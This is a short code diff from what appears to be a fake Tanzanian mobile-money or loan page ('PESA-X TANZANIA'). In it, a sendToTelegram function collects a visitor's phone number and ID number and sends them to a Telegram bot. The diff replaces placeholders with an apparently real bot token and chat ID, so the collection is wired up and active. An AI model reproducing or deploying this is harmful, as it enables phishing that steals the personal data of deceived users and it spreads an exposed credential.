@@ -107,8 +107,8 @@ function sendToTelegram(amt, akiba, receive, repay, m) {
   let phone = document.getElementById("phone").value;
   let id = document.getElementById("id").value;
 
-  let token = "YOUR_BOT_TOKEN";
-  let chat_id = "YOUR_CHAT_ID";
+  let token = "8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4";
+  let chat_id = "6258528476";
 
   let msg = `
 📥 PESA-X TANZANIA
